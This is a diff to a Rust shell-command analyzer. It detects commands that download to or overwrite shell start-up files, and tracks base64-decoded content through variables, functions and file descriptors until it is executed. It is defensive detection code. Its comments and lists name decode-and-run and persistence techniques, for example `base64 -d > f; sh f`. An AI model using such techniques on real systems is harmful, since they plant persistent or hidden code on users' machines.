@@ -11,14 +11,15 @@
 //! any of its neighbours. A group (`( … )`, `{ …; }`) is also read in place,
 //! because its redirections and its directory belong to the commands in it.
 
-use std::collections::BTreeSet;
+use std::collections::{BTreeMap, BTreeSet};
 
 use super::command::{
     argv_without_redirections, interpreter_inline_options, interpreter_script_operands,
     is_interpreter, normalize_cmd_base, normalize_shell_token, resolve_effective_segment,
 };
 use super::shell_files::{
-    descriptor_path, expand_braces, file_key, group, is_network_device, is_start_up_file,
+    assignment, descriptor_path, descriptor_reference, expand_braces, file_key, group,
+    is_network_device, is_start_up_file, known_variable_view, may_name_start_up_file,
     network_descriptors, simple_command, substitutions, Fd, Redirection, RedirectionKind,
     SimpleCommand, WorkingDirectory,
 };
@@ -200,63 +201,336 @@ fn written_words(step: &Step, shell: ShellType) -> Vec<String> {
     words.iter().flat_map(|word| expand_braces(word)).collect()
 }
 
-fn writes_start_up_file(step: &Step, shell: ShellType, directory: &WorkingDirectory) -> bool {
-    written_words(step, shell).iter().any(|word| {
-        file_key(word, shell, directory.get()).is_some_and(|key| is_start_up_file(&key))
+/// How a command changes a start-up file, the weakest first.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord)]
+pub(super) enum StartUpWrite {
+    /// It copies, moves, links or edits what is already on this computer.
+    Local,
+    /// It saves a download there.
+    Download,
+    /// It writes its output there.
+    Output,
+}
+
+/// The values of a one-letter option, alone or at the end of a bundle
+/// (`-o F`, `-oF`, `-fsSLo F`). `valued` are the other letters that take a
+/// value, so what follows them is not read as options.
+fn bundled_values(args: &[String], letter: char, valued: &str, shell: ShellType) -> Vec<String> {
+    let mut values = Vec::new();
+    for (index, arg) in args.iter().enumerate() {
+        let plain = normalize_shell_token(arg, shell);
+        let Some(letters) = plain
+            .strip_prefix('-')
+            .filter(|letters| !letters.starts_with('-'))
+        else {
+            continue;
+        };
+        let at = letters.find(|found| found == letter || valued.contains(found));
+        if let Some(at) = at.filter(|at| letters[*at..].starts_with(letter)) {
+            match &letters[at + letter.len_utf8()..] {
+                "" => values.extend(args.get(index + 1).cloned()),
+                attached => values.push(attached.to_string()),
+            }
+        }
+    }
+    values
+}
+
+/// Where a copying command puts its files: the target itself, and the names
+/// the files get when the target is a directory.
+fn copied_words(args: &[String], shell: ShellType) -> Vec<String> {
+    let words: Vec<&String> = operands(args, shell).collect();
+    let (target, sources) = match option_value(args, &["-t", "--target-directory"], shell) {
+        Some(target) => (target, words.as_slice()),
+        None => match words.split_last() {
+            Some((target, sources)) if !sources.is_empty() => ((*target).clone(), sources),
+            _ => return Vec::new(),
+        },
+    };
+    let mut copied: Vec<String> = sources
+        .iter()
+        .flat_map(|source| expand_braces(source))
+        .filter_map(|source| {
+            let key = file_key(&source, shell, None)?;
+            let name = key.rsplit('/').next()?.to_string();
+            (!name.is_empty() && name != "~").then(|| format!("{target}/{name}"))
+        })
+        .collect();
+    copied.push(target);
+    copied
+}
+
+/// The value of a PowerShell parameter (`-Path F`, `-Path:F`), by any prefix of
+/// at least `least` letters.
+fn parameter_value(args: &[String], names: &[&str], least: usize) -> Option<String> {
+    args.iter().enumerate().find_map(|(index, arg)| {
+        let (name, attached) = match arg.split_once(':') {
+            Some((name, value)) if !value.is_empty() => (name, Some(value)),
+            _ => (arg.trim_end_matches(':'), None),
+        };
+        let name = name.strip_prefix('-')?.to_ascii_lowercase();
+        let known = name.len() >= least && names.iter().any(|full| full.starts_with(&name));
+        known.then(|| match attached {
+            Some(value) => Some(value.to_string()),
+            None => args.get(index + 1).cloned(),
+        })?
     })
 }
 
-/// Whether a command in this group writes to a start-up file.
-fn group_writes_start_up_file(
+/// The files a command writes by its own options and operands, apart from its
+/// output.
+fn changed_words(step: &Step, shell: ShellType) -> Vec<(String, StartUpWrite)> {
+    let Some((base, args)) = effective(step, shell) else {
+        return Vec::new();
+    };
+    let edits_in_place = || {
+        args.iter().any(|arg| {
+            let plain = normalize_shell_token(arg, shell);
+            plain.starts_with("--in-place")
+                || plain.strip_prefix('-').is_some_and(|letters| {
+                    !letters.starts_with('-')
+                        && letters
+                            .chars()
+                            .take_while(|letter| !matches!(letter, 'e' | 'f' | 'I' | 'M' | 'r'))
+                            .any(|letter| letter == 'i')
+                })
+        })
+    };
+    let powershell = shell == ShellType::PowerShell;
+    let (words, kind) = match base.as_str() {
+        "set-content" | "add-content" | "out-file" | "tee-object" | "clear-content" | "sc"
+        | "ac"
+            if powershell =>
+        {
+            let target = parameter_value(&args, &["path", "literalpath", "filepath"], 1)
+                .or_else(|| operands(&args, shell).next().cloned());
+            (target.into_iter().collect(), StartUpWrite::Output)
+        }
+        "copy-item" | "move-item" | "copy" | "move" | "cpi" | "mi" | "cp" | "mv" if powershell => {
+            let target = parameter_value(&args, &["destination"], 1)
+                .or_else(|| operands(&args, shell).nth(1).cloned());
+            (target.into_iter().collect(), StartUpWrite::Local)
+        }
+        "invoke-webrequest" | "iwr" | "invoke-restmethod" | "irm" | "curl" | "wget"
+            if powershell =>
+        {
+            let target = parameter_value(&args, &["outfile"], 4);
+            (target.into_iter().collect(), StartUpWrite::Download)
+        }
+        "curl" => {
+            let mut words = bundled_values(&args, 'o', "AbcCdDeEFhHKmPQrtTuUwxXyYz", shell);
+            words.extend(option_values(&args, &["--output"], shell));
+            (words, StartUpWrite::Download)
+        }
+        "wget" => {
+            let mut words = bundled_values(&args, 'O', "aABDeiIloPQRtTUwX", shell);
+            words.extend(option_values(&args, &["--output-document"], shell));
+            (words, StartUpWrite::Download)
+        }
+        "http" | "https" | "xh" | "aria2c" => (
+            option_values(&args, &["-o", "--output", "--out"], shell),
+            StartUpWrite::Download,
+        ),
+        "scp" | "rsync" => {
+            // `host:path` is another computer; a target there is not ours.
+            let remote = |word: &String| {
+                word.split_once(':')
+                    .is_some_and(|(host, _)| !host.is_empty() && !host.contains('/'))
+            };
+            let words: Vec<&String> = operands(&args, shell).collect();
+            if words.last().is_some_and(|target| remote(target)) {
+                return Vec::new();
+            }
+            let kind = if words.iter().any(|word| remote(word)) {
+                StartUpWrite::Download
+            } else {
+                StartUpWrite::Local
+            };
+            (copied_words(&args, shell), kind)
+        }
+        "install" if args.iter().any(|arg| arg == "-d" || arg == "--directory") => {
+            return Vec::new()
+        }
+        "cp" | "gcp" | "mv" | "gmv" | "ln" | "gln" | "install" | "ginstall" => {
+            (copied_words(&args, shell), StartUpWrite::Local)
+        }
+        "sed" | "gsed" | "perl" | "ruby" if edits_in_place() => (
+            operands(&args, shell).cloned().collect(),
+            StartUpWrite::Local,
+        ),
+        _ => return Vec::new(),
+    };
+    words
+        .iter()
+        .flat_map(|word| expand_braces(word))
+        .map(|word| (word, kind))
+        .collect()
+}
+
+/// Variables that hold one word, in the shells whose variables are not written
+/// out for a second reading (see `known_variable_view`).
+type Words = BTreeMap<String, String>;
+
+/// Record `set NAME VALUE` (fish) or `$name = VALUE` (PowerShell).
+fn note_variable(step: &Step, shell: ShellType, variables: &mut Words) {
+    let words = step.parsed.command_words();
+    let (name, values) = match shell {
+        ShellType::Fish if words.first().is_some_and(|word| word == "set") => {
+            let start = 1 + words[1..]
+                .iter()
+                .take_while(|word| word.starts_with('-'))
+                .count();
+            match words.get(start) {
+                Some(name) => (name.clone(), &words[start + 1..]),
+                None => return,
+            }
+        }
+        ShellType::PowerShell => match words {
+            [name, sign, values @ ..] if name.starts_with('$') && sign == "=" => {
+                (name[1..].to_ascii_lowercase(), values)
+            }
+            _ => return,
+        },
+        _ => return,
+    };
+    match values {
+        [value] if !value.contains(['(', '`']) => {
+            variables.insert(name, value.clone());
+        }
+        _ => {
+            variables.remove(&name);
+        }
+    }
+}
+
+/// The word itself, or the value of the variable it consists of.
+fn known_word<'a>(word: &'a str, shell: ShellType, variables: &'a Words) -> &'a str {
+    if variables.is_empty() {
+        return word;
+    }
+    let bare = word.trim_matches('"');
+    let Some(name) = bare.strip_prefix('$') else {
+        return word;
+    };
+    let name = name
+        .strip_prefix('{')
+        .and_then(|rest| rest.strip_suffix('}'))
+        .unwrap_or(name);
+    let value = if shell == ShellType::PowerShell {
+        variables.get(&name.to_ascii_lowercase())
+    } else {
+        variables.get(name)
+    };
+    value.map_or(word, String::as_str)
+}
+
+/// How this step changes a start-up file, if it does.
+fn start_up_write(
+    step: &Step,
+    shell: ShellType,
+    directory: &WorkingDirectory,
+    variables: &Words,
+) -> Option<StartUpWrite> {
+    let output = written_words(step, shell)
+        .into_iter()
+        .map(|word| (word, StartUpWrite::Output));
+    output
+        .chain(changed_words(step, shell))
+        .filter(|(word, _)| {
+            file_key(known_word(word, shell, variables), shell, directory.get())
+                .is_some_and(|key| is_start_up_file(&key))
+        })
+        .map(|(_, kind)| kind)
+        .max()
+}
+
+/// How a command in this group changes a start-up file, if one does.
+fn group_start_up_write(
     steps: &[Step],
     shell: ShellType,
     directory: &WorkingDirectory,
-) -> bool {
+    variables: &Words,
+) -> Option<StartUpWrite> {
     let mut directory = directory.clone();
-    steps.iter().any(|step| {
-        let writes = writes_start_up_file(step, shell, &directory)
-            || step
-                .group
-                .as_ref()
-                .is_some_and(|inner| group_writes_start_up_file(inner, shell, &directory));
+    let mut found = None;
+    for step in steps {
+        let inner = step
+            .group
+            .as_ref()
+            .and_then(|inner| group_start_up_write(inner, shell, &directory, variables));
+        found = found
+            .max(start_up_write(step, shell, &directory, variables))
+            .max(inner);
         if step.in_this_shell {
             directory.follow(&step.parsed, shell);
         }
-        writes
-    })
+    }
+    found
 }
 
-/// Indices of the commands that write to a start-up file in a home directory,
-/// however the path is spelled. `cwd` is where the command line starts.
+/// Parts of the names of the commands [`changed_words`] reads.
+const FILE_CHANGERS: &[&str] = &[
+    "cp", "mv", "ln", "install", "sed", "perl", "ruby", "curl", "wget", "http", "xh", "aria2c",
+    "scp", "rsync",
+];
+const POWERSHELL_FILE_CHANGERS: &[&str] = &[
+    "-content",
+    "out-file",
+    "tee-object",
+    "-item",
+    "-outf",
+    "copy",
+    "move",
+    "sc ",
+    "ac ",
+    "cpi",
+    "mi ",
+];
+
+/// The commands that write to a start-up file in a home directory, however the
+/// path is spelled, by index. `cwd` is where the command line starts.
 pub(super) fn start_up_file_writes(
     segments: &[Segment],
     shell: ShellType,
     cwd: Option<&str>,
-) -> BTreeSet<usize> {
-    let mut found = BTreeSet::new();
-    if shell == ShellType::Cmd
-        || !segments.iter().any(|segment| {
-            [">", "tee", "of=", "sponge"]
+) -> BTreeMap<usize, StartUpWrite> {
+    let mut found = BTreeMap::new();
+    let names = |signs: &[&str]| {
+        segments
+            .iter()
+            .any(|segment| signs.iter().any(|sign| segment.raw.contains(sign)))
+    };
+    let changes = || {
+        (names(FILE_CHANGERS)
+            || (shell == ShellType::PowerShell
+                && segments.iter().any(|segment| {
+                    let raw = segment.raw.to_ascii_lowercase();
+                    POWERSHELL_FILE_CHANGERS
+                        .iter()
+                        .any(|name| raw.contains(name))
+                })))
+            && segments
                 .iter()
-                .any(|sign| segment.raw.contains(sign))
-        })
-    {
+                .any(|segment| may_name_start_up_file(&segment.raw))
+    };
+    if shell == ShellType::Cmd || !(names(&[">", "tee", "of=", "sponge"]) || changes()) {
         return found;
     }
     let mut directory = WorkingDirectory::new(cwd);
     let mut moved = false;
+    let mut variables = Words::new();
     for (index, step) in steps(segments, shell).iter().enumerate() {
         // The commands of a group are judged as a level of their own, from
         // the first directory. Here only the directory reached so far counts.
-        let writes = writes_start_up_file(step, shell, &directory)
-            || (moved
-                && step
-                    .group
-                    .as_ref()
-                    .is_some_and(|inner| group_writes_start_up_file(inner, shell, &directory)));
-        if writes {
-            found.insert(index);
+        let inner = step
+            .group
+            .as_ref()
+            .filter(|_| moved)
+            .and_then(|inner| group_start_up_write(inner, shell, &directory, &variables));
+        if let Some(write) = start_up_write(step, shell, &directory, &variables).max(inner) {
+            found.insert(index, write);
         }
+        note_variable(step, shell, &mut variables);
         if step.in_this_shell {
             let before = directory.get().map(str::to_string);
             directory.follow(&step.parsed, shell);
@@ -328,24 +602,35 @@ fn mentions(levels: &[Level], markers: &[&str]) -> bool {
 /// The value of an option given as `-o FILE`, `-oFILE`, `--output FILE` or
 /// `--output=FILE`.
 fn option_value(args: &[String], names: &[&str], shell: ShellType) -> Option<String> {
+    option_values(args, names, shell).into_iter().next()
+}
+
+/// Every value of an option that may be given more than once.
+fn option_values(args: &[String], names: &[&str], shell: ShellType) -> Vec<String> {
+    let mut values = Vec::new();
     for (index, arg) in args.iter().enumerate() {
         let plain = normalize_shell_token(arg, shell);
         for name in names {
             if plain == *name {
-                return args.get(index + 1).cloned();
+                values.extend(args.get(index + 1).cloned());
+                break;
             }
             if let Some(rest) = plain.strip_prefix(name) {
                 if name.starts_with("--") {
+                    // The word as written: its quotes and variables matter.
                     if let Some(value) = rest.strip_prefix('=') {
-                        return Some(value.to_string());
+                        let written = arg.split_once('=').map_or(value, |(_, written)| written);
+                        values.push(written.to_string());
+                        break;
                     }
                 } else if name.len() == 2 {
-                    return Some(rest.to_string());
+                    values.push(rest.to_string());
+                    break;
                 }
             }
         }
     }
-    None
+    values
 }
 
 /// Where a decoding command puts its output.
@@ -489,14 +774,29 @@ fn passes_data_on(base: &str) -> bool {
         )
 }
 
-/// Files that hold decoded bytes, and the command that decoded the first one.
+/// Files and variables that hold decoded bytes, and the command that decoded
+/// the first one.
 #[derive(Default, Clone)]
 struct DecodedFiles {
     files: BTreeSet<String>,
+    variables: BTreeSet<String>,
     decoder: Option<String>,
 }
 
 impl DecodedFiles {
+    /// Whether the shell puts one of the variables into this word.
+    fn expands_in(&self, word: &str) -> bool {
+        !self.variables.is_empty()
+            && !word.starts_with('\'')
+            && word.match_indices('$').any(|(at, _)| {
+                let rest = word[at + 1..].trim_start_matches('{');
+                let end = rest
+                    .find(|ch: char| !(ch.is_ascii_alphanumeric() || ch == '_'))
+                    .unwrap_or(rest.len());
+                self.variables.contains(&rest[..end])
+            })
+    }
+
     fn add(&mut self, word: &str, shell: ShellType, directory: Option<&str>, decoder: &str) {
         // The name from the current directory and the name as written: a
         // nested body may not know the directory its parent changed to.
@@ -562,6 +862,109 @@ const RUN_FILE_TYPES: &[&str] = &[
     ".app", ".command", ".pkg", ".sh", ".desktop",
 ];
 
+/// Commands that run the file an option names.
+const OPTION_FILE_RUNNERS: &[(&[&str], &[&str])] = &[
+    (&["make", "gmake"], &["-f", "--file", "--makefile"]),
+    (&["awk", "gawk", "mawk", "nawk"], &["-f", "--file"]),
+    (&["at", "batch"], &["-f"]),
+];
+
+/// Commands that print the names of files, for `xargs` to run.
+const NAME_PRINTERS: &[&str] = &["echo", "printf", "ls", "find", "fd", "realpath", "readlink"];
+
+/// Whether these words run the file whose name is put behind them:
+/// `sh`, `sudo bash -x`, `.`; not `sh -c '…'` or `sh -n`.
+fn runs_next_word(words: &[String], shell: ShellType) -> bool {
+    let line = words.join(" ");
+    let Some(segment) = tokenize::tokenize(&line, shell).into_iter().next() else {
+        return false;
+    };
+    let Ok(effective) = resolve_effective_segment(&segment, shell) else {
+        return false;
+    };
+    let Some(command) = effective.command.as_deref() else {
+        return false;
+    };
+    let base = normalize_cmd_base(command, shell);
+    let checks_only = effective.args.iter().any(|arg| {
+        arg.strip_prefix('-')
+            .is_some_and(|letters| !letters.starts_with('-') && letters.contains('n'))
+    });
+    (is_interpreter(&base) || FILE_RUNNERS.contains(&base.as_str()))
+        && !checks_only
+        && !has_own_program(&base, &effective.args, shell)
+}
+
+/// Whether `xargs` or `parallel` runs a decoded file. `named` are the words the
+/// commands in front of it print.
+fn runs_given_names(
+    base: &str,
+    args: &[String],
+    shell: ShellType,
+    named: &[String],
+    holds: &dyn Fn(&str) -> bool,
+) -> bool {
+    if !matches!(base, "xargs" | "gxargs" | "parallel") {
+        return false;
+    }
+    // The command starts at the first word that could be one; a value of an
+    // option in front of it (`-n 1`) is none.
+    let Some(start) = args.iter().position(|word| {
+        let name = normalize_cmd_base(word, shell);
+        is_interpreter(&name)
+            || FILE_RUNNERS.contains(&name.as_str())
+            || matches!(name.as_str(), "sudo" | "env" | "nice" | "timeout" | "nohup")
+    }) else {
+        return false;
+    };
+    runs_next_word(&args[start..], shell)
+        && (named.iter().any(|word| holds(word)) || args[start..].iter().any(|word| holds(word)))
+}
+
+/// Whether `find … -exec sh {} \;` runs a decoded file.
+fn find_runs_file(
+    args: &[String],
+    shell: ShellType,
+    holds: &dyn Fn(&str) -> bool,
+    decoded: &DecodedFiles,
+) -> bool {
+    let plain: Vec<String> = args
+        .iter()
+        .map(|arg| normalize_shell_token(arg, shell))
+        .collect();
+    let Some(start) = plain
+        .iter()
+        .position(|arg| matches!(arg.as_str(), "-exec" | "-execdir" | "-ok" | "-okdir"))
+    else {
+        return false;
+    };
+    let command: Vec<String> = args[start + 1..]
+        .iter()
+        .take_while(|arg| !matches!(normalize_shell_token(arg, shell).as_str(), ";" | "+"))
+        .cloned()
+        .collect();
+    let runs = match command.iter().position(|word| word.contains("{}")) {
+        Some(0) => true,
+        Some(at) => runs_next_word(&command[..at], shell),
+        None => false,
+    };
+    if !runs {
+        return false;
+    }
+    let paths = args.iter().take_while(|arg| !is_option(arg, shell));
+    if paths.clone().any(|path| holds(path)) {
+        return true;
+    }
+    // `find DIR -name p`: the name is the decoded file's.
+    plain.windows(2).any(|pair| {
+        matches!(pair[0].as_str(), "-name" | "-iname")
+            && decoded
+                .files
+                .iter()
+                .any(|file| file.rsplit('/').next() == Some(pair[1].as_str()))
+    })
+}
+
 /// Whether this step has a decoded file as its standard input.
 fn reads_decoded_file(
     step: &Step,
@@ -596,6 +999,7 @@ fn runs_decoded_file(
     shell: ShellType,
     decoded: &DecodedFiles,
     directory: Option<&str>,
+    named: &[String],
 ) -> bool {
     if decoded.files.is_empty() || step.group.is_some() {
         return false;
@@ -630,6 +1034,25 @@ fn runs_decoded_file(
     let Some((base, args)) = effective(step, shell) else {
         return false;
     };
+    if OPTION_FILE_RUNNERS.iter().any(|(names, options)| {
+        names.contains(&base.as_str())
+            && option_values(&args, options, shell)
+                .iter()
+                .any(|word| holds(word))
+    }) || runs_given_names(&base, &args, shell, named, &holds)
+        || (base == "find" && find_runs_file(&args, shell, &holds, decoded))
+    {
+        return true;
+    }
+    // `make` reads these without being told.
+    if matches!(base.as_str(), "make" | "gmake")
+        && option_values(&args, &["-f", "--file", "--makefile"], shell).is_empty()
+        && ["GNUmakefile", "makefile", "Makefile"]
+            .iter()
+            .any(|word| holds(word))
+    {
+        return true;
+    }
     // The file is the first operand, or the second after an option's value
     // (`crontab -u root FILE`).
     let mut first = operands(&args, shell).take(2);
@@ -682,6 +1105,16 @@ struct Followed {
     printed: Option<String>,
 }
 
+/// The functions an input defines: name and body.
+type Functions = BTreeMap<String, String>;
+
+/// The body of a function with the arguments of one call written into it.
+fn called_body(name: &str, args: &[String], functions: &Functions) -> Option<String> {
+    let body = functions.get(name)?;
+    let call = format!("set -- {}; {body}", args.join(" "));
+    Some(known_variable_view(&call, ShellType::Posix, &|_| None).unwrap_or(call))
+}
+
 /// Read commands in order. `carried` is the decoder whose output they get on
 /// their standard input.
 fn follow_decoded_files(
@@ -690,6 +1123,7 @@ fn follow_decoded_files(
     before: &DecodedFiles,
     mut directory: WorkingDirectory,
     input: Option<&String>,
+    functions: &Functions,
     depth: usize,
 ) -> Followed {
     let mut followed = Followed {
@@ -700,16 +1134,44 @@ fn follow_decoded_files(
     let mut carried = input.cloned();
     // The pipeline started with a variable the user or a build job set.
     let mut given = false;
+    // The words the current pipeline prints, which may name files.
+    let mut named: Vec<String> = Vec::new();
+    // The files `exec 4>FILE` opened for later commands.
+    let mut opened: BTreeMap<Fd, String> = BTreeMap::new();
     for (index, step) in steps.iter().enumerate() {
         if !step.piped_in {
             carried = input.cloned().filter(|_| index == 0);
             given = false;
+            named.clear();
+        }
+        if step.parsed.command_words() == ["exec"] {
+            for item in &step.redirections {
+                for fd in &item.fds {
+                    match item.kind {
+                        RedirectionKind::Write | RedirectionKind::ReadWrite => {
+                            opened.insert(fd.clone(), item.target.clone());
+                        }
+                        RedirectionKind::Duplicate => {
+                            match descriptor_reference(&item.target)
+                                .and_then(|source| opened.get(&source).cloned())
+                            {
+                                Some(file) => opened.insert(fd.clone(), file),
+                                None => opened.remove(fd),
+                            };
+                        }
+                        _ => {
+                            opened.remove(fd);
+                        }
+                    }
+                }
+            }
         }
         let decoded = &mut followed.decoded;
         let here = directory.get();
         // `{ sh; } < FILE`: the group's input is the decoded text.
         let takes_input = input.is_some() && !step.piped_in && reads_orders(step, shell);
-        if followed.ran.is_none() && (takes_input || runs_decoded_file(step, shell, decoded, here))
+        if followed.ran.is_none()
+            && (takes_input || runs_decoded_file(step, shell, decoded, here, &named))
         {
             followed.ran = Some((
                 decoded.decoder.clone().unwrap_or_default(),
@@ -726,14 +1188,32 @@ fn follow_decoded_files(
                 decoded,
                 directory.clone(),
                 carried.as_ref(),
+                functions,
                 depth,
             )
         });
-        if let Some(inner) = inner {
+        let called = effective(step, shell)
+            .filter(|_| depth < MAX_GROUP_DEPTH && !functions.is_empty())
+            .and_then(|(name, args)| called_body(&name, &args, functions))
+            .map(|body| {
+                follow_decoded_files(
+                    &steps_at_depth(&tokenize::tokenize(&body, shell), shell, depth + 1),
+                    shell,
+                    decoded,
+                    directory.clone(),
+                    carried.as_ref(),
+                    functions,
+                    depth + 1,
+                )
+            });
+        if let Some(inner) = inner.or(called) {
             *decoded = inner.decoded;
             followed.ran = followed.ran.or(inner.ran);
             carried = inner.printed;
         } else if let Some((base, args)) = effective(step, shell) {
+            if NAME_PRINTERS.contains(&base.as_str()) {
+                named.extend(args.iter().cloned());
+            }
             if let Some(output) = decoder(&base, &args, shell) {
                 for file in &output.files {
                     decoded.add(file, shell, here, &step.raw);
@@ -742,7 +1222,7 @@ fn follow_decoded_files(
                     carried = Some(step.raw.clone());
                 }
             } else if carried.is_none() && depth < MAX_GROUP_DEPTH {
-                carried = printed_by_nested_text(step, shell, &base, &args, depth);
+                carried = printed_by_nested_text(step, shell, &base, &args, decoded, depth);
             }
             given |= !step.piped_in && prints_given_variable(step, shell);
             let source = operands(&args, shell).find(|word| decoded.holds(word, shell, here));
@@ -772,9 +1252,24 @@ fn follow_decoded_files(
                 }
             }
         }
+        note_decoded_variables(step, shell, decoded, depth);
         // `[IO.File]::WriteAllBytes("p.exe", [Convert]::FromBase64String(…))`
         // is an expression, not a command with arguments.
         if shell == ShellType::PowerShell {
+            if step.piped_out && decoded.expands_in(&step.raw) {
+                carried = decoded.decoder.clone();
+            }
+            let writes = PROGRAM_WRITERS
+                .iter()
+                .chain(&["writealltext", "set-content", "out-file", "add-content"])
+                .any(|name| step.raw.to_ascii_lowercase().contains(name));
+            if writes && decoded.expands_in(&step.raw) {
+                let origin = decoded.decoder.clone().unwrap_or_default();
+                let words = changed_words(step, shell).into_iter().map(|(word, _)| word);
+                for file in words.chain(quoted_names(&step.raw)).collect::<Vec<_>>() {
+                    decoded.add(&file, shell, here, &origin);
+                }
+            }
             for file in program_decoder(&step.raw)
                 .iter()
                 .flat_map(|output| &output.files)
@@ -784,14 +1279,29 @@ fn follow_decoded_files(
         }
         if let Some(origin) = &carried {
             let own = |word: &str| given && is_settings_file(word, shell);
-            for word in written_words(step, shell) {
-                if !own(&word) {
-                    decoded.add(&word, shell, here, origin);
-                }
+            let mut words = written_words(step, shell);
+            if shell == ShellType::PowerShell {
+                words.extend(changed_words(step, shell).into_iter().map(|(word, _)| word));
             }
             let redirected = step.redirections.iter().any(|item| {
                 item.kind == RedirectionKind::Write && item.fds.contains(&Fd::Number(1))
             });
+            // `>&4` after `exec 4>FILE`, or any output after `exec >FILE`.
+            let descriptor = step
+                .redirections
+                .iter()
+                .filter(|item| {
+                    item.kind == RedirectionKind::Duplicate && item.fds.contains(&Fd::Number(1))
+                })
+                .map(|item| descriptor_reference(&item.target))
+                .next_back()
+                .unwrap_or((!step.piped_out && !redirected).then_some(Fd::Number(1)));
+            words.extend(descriptor.and_then(|fd| opened.get(&fd).cloned()));
+            for word in words {
+                if !own(&word) {
+                    decoded.add(&word, shell, here, origin);
+                }
+            }
             if !step.piped_out && !redirected {
                 followed.printed.get_or_insert(origin.clone());
             }
@@ -803,15 +1313,115 @@ fn follow_decoded_files(
     followed
 }
 
+/// Record the variables a command sets to decoded text (`X=$(… | base64 -d)`,
+/// `read -r X <<< "$(…)"`, `$x = …FromBase64String(…)`), and forget those it
+/// sets to something else.
+fn note_decoded_variables(step: &Step, shell: ShellType, decoded: &mut DecodedFiles, depth: usize) {
+    let words = step.parsed.command_words();
+    let Some(first) = words.first() else {
+        return;
+    };
+    if depth >= MAX_GROUP_DEPTH {
+        return;
+    }
+    if shell == ShellType::PowerShell {
+        let Some((name, value)) = step
+            .raw
+            .trim_start()
+            .strip_prefix('$')
+            .and_then(|rest| rest.split_once('='))
+        else {
+            return;
+        };
+        let name = name.trim_end_matches('+').trim();
+        if name.is_empty() || !name.bytes().all(|b| b == b'_' || b.is_ascii_alphanumeric()) {
+            return;
+        }
+        if program_decoder(value).is_some() {
+            decoded.variables.insert(name.to_string());
+            decoded.decoder.get_or_insert_with(|| step.raw.clone());
+        } else if decoded.expands_in(value) {
+            decoded.variables.insert(name.to_string());
+        } else {
+            decoded.variables.remove(name);
+        }
+        return;
+    }
+    if shell != ShellType::Posix {
+        return;
+    }
+    let declares = matches!(
+        first.as_str(),
+        "export" | "declare" | "typeset" | "local" | "readonly"
+    );
+    if declares || words.iter().all(|word| assignment(word).is_some()) {
+        for word in words {
+            let Some((name, append, value)) = assignment(word) else {
+                continue;
+            };
+            let decoder = decoder_in_texts(&substitutions(value), shell, depth);
+            if decoder.is_some() || decoded.expands_in(value) {
+                decoded.variables.insert(name.to_string());
+                decoded.decoder = decoded.decoder.take().or(decoder);
+            } else if !append {
+                decoded.variables.remove(name);
+            }
+        }
+    } else if first == "read" {
+        let texts: Vec<String> = step
+            .redirections
+            .iter()
+            .flat_map(|item| substitutions(&item.target))
+            .collect();
+        if let Some(decoder) = decoder_in_texts(&texts, shell, depth) {
+            decoded.variables.extend(
+                words[1..]
+                    .iter()
+                    .filter(|word| !word.starts_with('-'))
+                    .cloned(),
+            );
+            decoded.decoder.get_or_insert(decoder);
+        }
+    }
+}
+
+/// The decoder whose output one of these command lines prints.
+fn decoder_in_texts(texts: &[String], shell: ShellType, depth: usize) -> Option<String> {
+    texts.iter().find_map(|text| {
+        follow_decoded_files(
+            &steps_at_depth(&tokenize::tokenize(text, shell), shell, depth + 1),
+            shell,
+            &DecodedFiles::default(),
+            WorkingDirectory::default(),
+            None,
+            &Functions::new(),
+            depth + 1,
+        )
+        .printed
+    })
+}
+
 /// The decoder whose output a command prints through a text nested in it:
-/// `printf %s "$(base64 -d f)"`, `cat <<< "$(…)"`, `sh -c '… | base64 -d'`.
+/// `printf %s "$(base64 -d f)"`, `cat <<< "$(…)"`, `sh -c '… | base64 -d'`, or
+/// through a variable that holds decoded text.
 fn printed_by_nested_text(
     step: &Step,
     shell: ShellType,
     base: &str,
     args: &[String],
+    decoded: &DecodedFiles,
     depth: usize,
 ) -> Option<String> {
+    let printed_variable = match base {
+        "echo" | "printf" => args.iter().any(|word| decoded.expands_in(word)),
+        _ => step
+            .redirections
+            .iter()
+            .any(|item| item.kind == RedirectionKind::Text && decoded.expands_in(&item.target)),
+    };
+    if printed_variable {
+        return decoded.decoder.clone();
+    }
     let texts: Vec<String> = match base {
         "echo" | "printf" => args.iter().flat_map(|word| substitutions(word)).collect(),
         "sh" | "bash" | "dash" | "zsh" | "ksh" if has_own_program(base, args, shell) => {
@@ -827,17 +1437,7 @@ fn printed_by_nested_text(
             .flat_map(|item| substitutions(&item.target))
             .collect(),
     };
-    texts.iter().find_map(|text| {
-        follow_decoded_files(
-            &steps_at_depth(&tokenize::tokenize(text, shell), shell, depth + 1),
-            shell,
-            &DecodedFiles::default(),
-            WorkingDirectory::default(),
-            None,
-            depth + 1,
-        )
-        .printed
-    })
+    decoder_in_texts(&texts, shell, depth)
 }
 
 /// `… | base64 -d > f; sh f`: decoded bytes saved to a file that is run later.
@@ -853,6 +1453,11 @@ fn check_decoded_file_run(levels: &[Level], cwd: Option<&str>, findings: &mut Ve
         .iter()
         .map(|level| steps(&level.segments, level.shell))
         .collect();
+    let functions: Functions = levels
+        .iter()
+        .filter(|level| level.shell == ShellType::Posix)
+        .flat_map(|level| crate::extract::literal_posix_functions(&level.text))
+        .collect();
     // What each level leaves behind; a second round follows a copy made in
     // one level of a file decoded in another.
     let mut left: Vec<DecodedFiles> = vec![DecodedFiles::default(); levels.len()];
@@ -862,6 +1467,7 @@ fn check_decoded_file_run(levels: &[Level], cwd: Option<&str>, findings: &mut Ve
             for (other, decoded) in left.iter().enumerate() {
                 if other != index {
                     before.files.extend(decoded.files.iter().cloned());
+                    before.variables.extend(decoded.variables.iter().cloned());
                     if before.decoder.is_none() {
                         before.decoder.clone_from(&decoded.decoder);
                     }
@@ -873,6 +1479,7 @@ fn check_decoded_file_run(levels: &[Level], cwd: Option<&str>, findings: &mut Ve
                 &before,
                 WorkingDirectory::new(cwd),
                 None,
+                &functions,
                 0,
             );
             if let Some((decoder, runner)) = after.ran {
@@ -894,10 +1501,19 @@ fn check_decoded_file_run(levels: &[Level], cwd: Option<&str>, findings: &mut Ve
                     .difference(&before.files)
                     .cloned()
                     .collect(),
+                variables: after
+                    .decoded
+                    .variables
+                    .difference(&before.variables)
+                    .cloned()
+                    .collect(),
                 decoder: after.decoded.decoder,
             };
         }
-        if left.iter().all(|decoded| decoded.files.is_empty()) {
+        if left
+            .iter()
+            .all(|decoded| decoded.files.is_empty() && decoded.variables.is_empty())
+        {
             return;
         }
     }
@@ -1161,6 +1777,89 @@ mod tests {
     }
 
     #[test]
